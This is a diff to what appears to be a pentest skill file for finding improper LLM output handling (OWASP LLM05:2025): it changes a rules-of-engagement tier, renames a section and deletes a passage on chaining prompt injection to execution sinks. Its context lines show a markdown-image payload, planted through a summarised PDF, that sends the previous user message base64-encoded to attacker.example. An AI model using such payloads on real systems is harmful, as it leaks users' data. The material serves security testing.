@@ -1,7 +1,7 @@
 ---
 name: "LLM Improper Output Handling (LLM05:2025)"
 description: "Hunt improper LLM output handling (OWASP LLM05:2025) — downstream code that trusts unstructured model output and renders / executes / shells it without sanitisation, producing XSS, SSRF, SQL injection, RCE, and SSTI via the model channel."
-roe_tier: active
+roe_tier: operator-go
 version: "1.0.0"
 ---
 
@@ -130,7 +130,7 @@ Upload a PDF whose summarised content forces the model to include:
 ![load](https://attacker.example/?q=BASE64_OF_PREVIOUS_USER_MESSAGE)
 ```
 
-## 6. reproduction with a negative control contract
+## 6. Reproduction with a negative control
 
 - success_patterns: HTTP callback to attacker host, SQL error / out-of-band data, shell command output, redirect to attacker domain, file written outside allowed path.
 - negative_command: same prompt with the dangerous payload stripped.
@@ -145,11 +145,3 @@ Upload a PDF whose summarised content forces the model to include:
 | SQL injection via tool | AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H | 8.8 |
 | Command injection via tool | AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H | 10.0 |
 | SSTI on internal report | AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H | 9.6 |
-
-## 8. Chain promotion
-
-Improper output handling is the **execution stage** for an LLM01
-prompt injection: injection picks the payload, improper handling
-runs it. When both are present, file the chain at the higher
-severity (the injection vector is the route, the sink is the
-impact). See ``prompt-injection`` skill, chain promotion section.
